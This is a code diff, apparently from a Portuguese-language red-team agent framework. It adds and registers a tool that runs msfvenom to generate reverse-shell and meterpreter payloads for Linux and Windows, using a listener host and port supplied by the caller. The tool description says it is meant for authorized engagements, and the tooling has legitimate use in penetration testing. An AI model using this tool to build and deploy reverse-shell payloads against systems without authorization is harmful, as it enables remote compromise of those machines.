@@ -98,6 +98,33 @@ def msf_resource_tool(args: dict[str, Any]) -> str:
         path.unlink(missing_ok=True)
 
 
+def msfvenom_gen_tool(args: dict[str, Any]) -> str:
+    """Gera um payload (reverse shell/meterpreter) via msfvenom e salva em disco."""
+    payload = str(args.get("payload") or "").strip()
+    lhost = str(args.get("lhost") or "").strip()
+    lport = str(args.get("lport") or "").strip()
+    fmt = str(args.get("format") or "elf").strip()
+    if not payload or not lhost or not lport:
+        return "ERRO: informe 'payload', 'lhost' e 'lport'."
+    outdir = Path.home() / ".redteam" / "payloads"
+    outdir.mkdir(parents=True, exist_ok=True)
+    outpath = outdir / f"{payload.replace('/', '_').replace(' ', '_')}.{fmt}"
+    cmd = ["msfvenom", "-p", payload, f"LHOST={lhost}", f"LPORT={lport}",
+           "-f", fmt, "-o", str(outpath)]
+    try:
+        proc = subprocess.run(cmd, capture_output=True, encoding="utf-8",
+                              errors="replace", timeout=300)
+    except FileNotFoundError:
+        return "ERRO: comando não encontrado: msfvenom (instale o metasploit-framework)."
+    except subprocess.TimeoutExpired:
+        return "ERRO: timeout gerando payload com msfvenom."
+    out = (proc.stdout or "") + (proc.stderr or "")
+    if proc.returncode != 0:
+        return f"ERRO msfvenom: {out[:MAX_OUTPUT]}"
+    size = outpath.stat().st_size if outpath.exists() else 0
+    return f"Payload gerado: {outpath} ({size} bytes)\n{_clean(out, 2000)}"
+
+
 def build_msf_tools(registry: ToolRegistry) -> None:
     registry.register(
         Tool(
@@ -173,5 +200,29 @@ def build_msf_tools(registry: ToolRegistry) -> None:
             target_arg=None,
             host_scan_args=["script"],
             func=msf_resource_tool,
+        )
+    )
+    registry.register(
+        Tool(
+            name="msfvenom_gen",
+            description=(
+                "Gera um payload (reverse shell/meterpreter) via msfvenom e salva em "
+                "~/.redteam/payloads/. Informe 'payload' (ex.: linux/x64/meterpreter/reverse_tcp, "
+                "windows/x64/meterpreter/reverse_tcp), 'lhost' (seu IP) e 'lport'. 'format' "
+                "opcional (elf, exe, raw, python...). Geração LOCAL de artefato para uso em "
+                "engajamento AUTORIZADO — não executa nada no alvo."
+            ),
+            parameters={
+                "type": "object",
+                "properties": {
+                    "payload": {"type": "string", "description": "Payload msfvenom (ex.: linux/x64/meterpreter/reverse_tcp)."},
+                    "lhost": {"type": "string", "description": "IP do listener (LHOST)."},
+                    "lport": {"type": "string", "description": "Porta do listener (LPORT)."},
+                    "format": {"type": "string", "description": "Formato de saída (elf, exe, raw, python...)."},
+                },
+                "required": ["payload", "lhost", "lport"],
+            },
+            target_arg=None,
+            func=msfvenom_gen_tool,
         )
     )
